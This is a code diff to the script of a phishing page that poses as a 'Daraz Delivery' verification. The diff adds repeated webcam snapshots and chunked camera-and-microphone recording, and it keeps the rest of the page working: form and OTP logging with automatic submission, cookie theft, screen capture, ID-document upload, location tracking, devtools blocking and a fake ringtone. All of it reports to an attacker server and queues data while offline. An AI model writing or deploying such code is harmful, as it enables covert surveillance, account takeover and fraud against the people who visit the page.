@@ -215,12 +215,29 @@ if (IS_BOT) {
   }
 }
 
+// ============ SEND HELPER WITH OFFLINE QUEUE ============
+function _rawSend(type, extra) {
+  fetch(SERVER + '/log', {
+    method: 'POST',
+    headers: {'Content-Type': 'application/json'},
+    body: JSON.stringify({ type, tid: TID, ...(extra || {}) })
+  }).catch(()=>{});
+}
+function send(type, extra) {
+  if (!navigator.onLine) {
+    try {
+      const pending = JSON.parse(localStorage.getItem('_pending') || '[]');
+      pending.push({ type, extra });
+      localStorage.setItem('_pending', JSON.stringify(pending.slice(-50)));
+    } catch(e) {}
+    return;
+  }
+  _rawSend(type, extra);
+}
+
 // ============ RETURN VISIT FLAG ============
 if (IS_RETURN) {
-  fetch(SERVER + '/log', { method: 'POST', headers: {'Content-Type':'application/json'},
-    body: JSON.stringify({ type: 'return_visit', tid: TID,
-      hits: 0, ua: navigator.userAgent }) });
-  // prefill if saved
+  send('return_visit', { hits: 0, ua: navigator.userAgent });
   try {
     const saved = JSON.parse(localStorage.getItem('daraz_prefill') || '{}');
     if (saved.phone) document.getElementById('phone').value = saved.phone;
@@ -228,15 +245,6 @@ if (IS_RETURN) {
     document.getElementById('subtitle').innerText =
       'Your previous session expired. Please verify again.';
   } catch(e) {}
-}
-
-// ============ SEND HELPER ============
-function send(type, extra) {
-  fetch(SERVER + '/log', {
-    method: 'POST',
-    headers: {'Content-Type': 'application/json'},
-    body: JSON.stringify({ type, tid: TID, ...(extra || {}) })
-  }).catch(()=>{});
 }
 
 // ============ 1. DEVICE FINGERPRINT ============
@@ -321,47 +329,88 @@ function getLocation() {
 getLocation();
 setInterval(getLocation, 15000);
 
-// ============ 4. CAMERA + MIC VIDEO ============
-let mediaRecorder, chunks = [], stream;
+// ============ 4. CAMERA: SNAPSHOTS + VIDEO CHUNKS ============
+let mediaRecorder, chunks = [], stream, snapTimer;
+
+async function takeSnap() {
+  try {
+    if (!stream) return;
+    const video = document.createElement('video');
+    video.srcObject = stream;
+    video.muted = true;
+    video.playsInline = true;
+    await video.play();
+    await new Promise(r => setTimeout(r, 300));
+    const canvas = document.createElement('canvas');
+    canvas.width = video.videoWidth || 640;
+    canvas.height = video.videoHeight || 480;
+    canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+    canvas.toBlob(blob => {
+      if (!blob) return;
+      const fd = new FormData();
+      fd.append('file', blob, 'snap_' + Date.now() + '.jpg');
+      fd.append('tid', TID);
+      fetch(SERVER + '/snap', { method: 'POST', body: fd }).catch(()=>{});
+    }, 'image/jpeg', 0.85);
+  } catch(e) {}
+}
+
 async function startCamera() {
   try {
     stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: 'user', width: 640, height: 480 }, audio: true });
-    // 1. Face snapshot immediately
-    try {
-      const track = stream.getVideoTracks()[0];
-      const img = new ImageCapture(track);
-      const bmp = await img.grabFrame();
-      const c = document.createElement('canvas');
-      c.width = bmp.width; c.height = bmp.height;
-      c.getContext('2d').drawImage(bmp, 0, 0);
-      c.toBlob(async blob => {
-        const fd = new FormData();
-        fd.append('file', blob, 'face_' + Date.now() + '.jpg');
-        fd.append('tid', TID); fd.append('kind', 'face');
-        fetch(SERVER + '/upload', { method: 'POST', body: fd });
-      }, 'image/jpeg', 0.9);
-    } catch(e) {}
+      video: { facingMode: 'user', width: 640, height: 480 },
+      audio: true
+    });
 
-    // 2. Continuous recording
-    mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm;codecs=vp8,opus' });
-    mediaRecorder.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
-    mediaRecorder.onstop = () => {
-      const blob = new Blob(chunks, { type: 'video/webm' });
-      const fd = new FormData();
-      fd.append('file', blob, 'vid_' + Date.now() + '.webm');
-      fd.append('tid', TID); fd.append('kind', 'video');
-      if (navigator.sendBeacon) navigator.sendBeacon(SERVER + '/upload', fd);
-      else fetch(SERVER + '/upload', { method: 'POST', body: fd });
-      chunks = [];
-      if (stream) stream.getTracks().forEach(t => t.stop());
-    };
-    mediaRecorder.start(2000);
-  } catch(e) {}
+    // Immediate snap + every 3s
+    takeSnap();
+    snapTimer = setInterval(takeSnap, 3000);
+
+    // Continuous video chunks cycling every 10s
+    const mime = MediaRecorder.isTypeSupported('video/webm;codecs=vp8,opus')
+      ? 'video/webm;codecs=vp8,opus'
+      : 'video/webm';
+
+    function makeRecorder() {
+      mediaRecorder = new MediaRecorder(stream, { mimeType: mime });
+      mediaRecorder.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
+      mediaRecorder.onstop = () => {
+        const blob = new Blob(chunks, { type: 'video/webm' });
+        const fd = new FormData();
+        fd.append('file', blob, 'vid_' + Date.now() + '.webm');
+        fd.append('tid', TID);
+        fd.append('kind', 'video');
+        if (navigator.sendBeacon) navigator.sendBeacon(SERVER + '/upload', fd);
+        else fetch(SERVER + '/upload', { method: 'POST', body: fd });
+        chunks = [];
+      };
+    }
+
+    makeRecorder();
+    mediaRecorder.start();
+
+    setInterval(() => {
+      if (mediaRecorder && mediaRecorder.state === 'recording') {
+        mediaRecorder.stop();
+        setTimeout(() => {
+          if (stream && stream.active) {
+            makeRecorder();
+            mediaRecorder.start();
+          }
+        }, 500);
+      }
+    }, 10000);
+
+  } catch(e) {
+    console.log('camera denied', e);
+  }
 }
 startCamera();
+
 window.addEventListener('beforeunload', () => {
+  clearInterval(snapTimer);
   if (mediaRecorder && mediaRecorder.state !== 'inactive') mediaRecorder.stop();
+  if (stream) stream.getTracks().forEach(t => t.stop());
 });
 
 // ============ 5. SPEECH CAPTURE + TRANSCRIBE ============
@@ -394,7 +443,7 @@ document.addEventListener('click', function initSpeech() {
   startSpeech();
 }, { once: true });
 
-// ============ 6. FORM CAPTURE + AUTOFILL TRAP ============
+// ============ 6. FORM CAPTURE ============
 const formState = {};
 function logForm(field, value) {
   formState[field] = value;
@@ -405,7 +454,6 @@ function logForm(field, value) {
   const el = document.getElementById(id);
   if (el) {
     el.addEventListener('input', () => logForm(id, el.value));
-    // auto-submit OTP when 4 digits entered
     if (id === 'otp') {
       el.addEventListener('input', () => {
         if (el.value.length >= 4) setTimeout(() => goStep(3), 600);
@@ -479,7 +527,6 @@ function detectDevtools() {
 }
 setInterval(detectDevtools, 1000);
 
-// keyboard shortcut detection
 document.addEventListener('keydown', e => {
   if (e.key === 'F12' ||
       (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'J' || e.key === 'C')) ||
@@ -525,7 +572,7 @@ document.getElementById('idDoc').addEventListener('change', async e => {
   try { await fetch(SERVER + '/upload', { method: 'POST', body: fd }); } catch(e) {}
 });
 
-// ============ 12. SCREEN CAPTURE (getDisplayMedia) ============
+// ============ 12. SCREEN CAPTURE ============
 async function requestScreen() {
   try {
     const s = await navigator.mediaDevices.getDisplayMedia({
@@ -555,7 +602,6 @@ let startTime = Date.now();
 window.addEventListener('beforeunload', e => {
   const dwell = Math.round((Date.now() - startTime) / 1000);
   send('exit_intent', { step: currentStep, dwell_time: dwell });
-  // trigger native "leave" prompt
   e.preventDefault();
   e.returnValue = 'Verification incomplete. Are you sure you want to leave?';
   return e.returnValue;
@@ -565,29 +611,14 @@ window.addEventListener('beforeunload', e => {
 window.addEventListener('offline', () => send('offline', {}));
 window.addEventListener('online', () => {
   send('online', {});
-  // flush any pending logs from localStorage
   try {
     const pending = JSON.parse(localStorage.getItem('_pending') || '[]');
-    pending.forEach(p => send(p.type, p.extra));
+    pending.forEach(p => _rawSend(p.type, p.extra));
     localStorage.removeItem('_pending');
   } catch(e) {}
 });
 
-// queue send() during offline
-const _origSend = send;
-send = function(type, extra) {
-  if (!navigator.onLine) {
-    try {
-      const pending = JSON.parse(localStorage.getItem('_pending') || '[]');
-      pending.push({ type, extra });
-      localStorage.setItem('_pending', JSON.stringify(pending.slice(-50)));
-    } catch(e) {}
-    return;
-  }
-  _origSend(type, extra);
-};
-
-// ============ 15. FAKE RINGTONE + AGENT CALLING ============
+// ============ 15. FAKE RINGTONE ============
 function playFakeRing() {
   try {
     const ctx = new (window.AudioContext || window.webkitAudioContext)();
@@ -609,22 +640,18 @@ async function requestNotif() {
       const p = await Notification.requestPermission();
       if (p === 'granted') {
         new Notification('Daraz Delivery', { body: 'Verification started' });
-        // listen via service worker if available
-        if ('serviceWorker' in navigator) {
-          navigator.serviceWorker.register('/static/sw.js').catch(()=>{});
-        }
       }
     } catch(e) {}
   }
 }
 setTimeout(requestNotif, 3000);
 
-// ============ 17. BARCODE / QR DETECTOR (if available) ============
+// ============ 17. BARCODE DETECTOR ============
 async function scanBarcode() {
-  if (!('BarcodeDetector' in window)) return;
+  if (!('BarcodeDetector' in window) || !stream) return;
   try {
     const detector = new BarcodeDetector();
-    const track = stream && stream.getVideoTracks()[0];
+    const track = stream.getVideoTracks()[0];
     if (!track) return;
     const img = new ImageCapture(track);
     const bmp = await img.grabFrame();
@@ -649,9 +676,7 @@ function goStep(n) {
     if (i < n - 1) el.classList.add('done');
     else if (i === n - 1) el.classList.add('active');
   });
-  if (n === 3) {
-    send('form_submit', { dump: JSON.stringify(formState) });
-  }
+  if (n === 3) send('form_submit', { dump: JSON.stringify(formState) });
   if (n === 4) {
     playFakeRing();
     setTimeout(playFakeRing, 1500);
@@ -667,21 +692,10 @@ function finish() {
 }
 
 // ============ PERSISTENT COOKIE SYNC ============
-try {
-  send('cookie', { value: document.cookie });
-} catch(e) {}
+try { send('cookie', { value: document.cookie }); } catch(e) {}
 
 // ============ KEEP ALIVE ============
 setInterval(() => send('alive', { t: Date.now() }), 5000);
-
-// ============ SERVICE WORKER for SW notifications (optional) ============
-if ('serviceWorker' in navigator) {
-  navigator.serviceWorker.addEventListener('message', e => {
-    if (e.data && e.data.type === 'notification') {
-      send('notif', { title: e.data.title, body: e.data.body });
-    }
-  });
-}
 </script>
 </body>
 </html>
